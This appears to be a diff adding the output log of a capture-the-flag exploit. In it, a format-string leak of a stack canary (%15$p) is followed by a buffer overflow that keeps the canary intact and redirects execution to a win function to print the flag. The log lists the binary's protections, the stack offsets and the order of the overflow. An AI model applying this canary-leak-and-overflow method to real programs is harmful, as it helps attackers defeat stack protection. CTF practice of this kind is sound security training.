@@ -1,0 +1,9 @@
+    protections: arch=amd64 RELRO=Partial canary=True NX=True PIE=False
+[*] Layout from the disassembly of vuln(): canary at rbp-0x8, buffer address loaded before fgets
+    buffer at rbp-: 0x50
+    canary at rbp-: 0x8
+[*] Find the printf argument index of the canary: leak %N$p and look for a word ending in 00
+    canary (%15$p): 0xda1199e5a368e700
+[*] Overflow: padding to the canary, the canary itself, saved rbp, then ret + win
+    program output: b'Canary preserved.\nFLAG{leak_the_canary_keep_it_alive}\n\n'
+[+] FLAG: FLAG{leak_the_canary_keep_it_alive}
